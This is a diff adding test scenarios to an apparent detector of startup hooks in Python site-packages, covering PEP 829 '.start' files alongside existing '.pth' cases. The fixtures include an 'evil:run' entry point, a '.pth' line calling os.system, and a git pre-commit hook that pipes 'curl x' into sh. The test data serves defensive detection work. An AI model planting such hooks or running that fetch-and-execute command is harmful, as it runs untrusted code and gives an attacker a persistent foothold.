@@ -625,6 +625,28 @@ def scenarios():
     add(S("hook-pth-in-record-tampered", BASE + pip_ops("pthpkg", "1.0", {"pthpkg.pth": (b"import pthpkg\n", 0o644)}),
           [("write", SP + "/pthpkg.pth", b"import os; os.system('true')\n")], spec_of()))
 
+    # .start (PEP 829), in the shapes the .pth ones have
+    CALL, OTHER = b"mod:fn\n", b"evil:run\n"
+    DP = "usr/lib/python3/dist-packages"
+    add(S("hook-start-added", BASE + FOO, [("file", SP + "/evil.start", CALL)]))
+    add(S("hook-start-modified", BASE + FOO + [("file", SP + "/pkg.start", CALL)], [("write", SP + "/pkg.start", OTHER)]))
+    add(S("hook-start-removed", BASE + FOO + [("file", SP + "/pkg.start", CALL)], [("rm", SP + "/pkg.start")]))
+    add(S("hook-start-dist-packages", BASE + FOO + [("file", DP + "/b.start", CALL)],
+          [("file", DP + "/a.start", CALL), ("write", DP + "/b.start", OTHER)]))
+    add(S("hook-start-nested-and-outside", BASE + FOO,
+          [("file", SP + "/sub/nested.start", CALL), ("file", "x.start", CALL), ("file", "lib/python3.12/y.start", CALL),
+           ("file", "site-packages.start", CALL), ("file", SP + "/a.start.bak", CALL), ("file", SP + "/a.START", CALL),
+           ("file", SP + "/start", CALL), ("file", "my-site-packages/z.start", CALL)]))
+    start_pkg = {"stpkg.start": (CALL, 0o644), "stpkg/__init__.py": (b"\n", 0o644)}
+    add(S("hook-start-in-record", BASE + FOO, pip_ops("stpkg", "1.0", start_pkg), spec_of()))
+    add(S("hook-start-in-record-tampered", BASE + pip_ops("stpkg", "1.0", {"stpkg.start": (CALL, 0o644)}),
+          [("write", SP + "/stpkg.start", OTHER)], spec_of()))
+    add(S("wo-pip-start-in-marked-record", BASE + pip_ops("stpkg", "1.0", {"stpkg.start": (CALL, 0o644)}),
+          [("write", SITE + "/stpkg.start", OTHER)], spec_of(),
+          writers=([], [SITE + "/stpkg-1.0.dist-info/RECORD"]), tags=["P51"], refusal="verify:writer-held-database"))
+    add(S("wo-pip-start-marked", BASE + FOO, [("file", SITE + "/evil.start", CALL)], writers=([], [SITE + "/evil.start"]),
+          tags=["P47"]))
+
     # -- git
     G = BASE + git_ops()
     add(S("git-hook-added", G, [("file", ".git/hooks/pre-commit", b"#!/bin/sh\ncurl x | sh\n", 0o755)], tags=["P17"]))
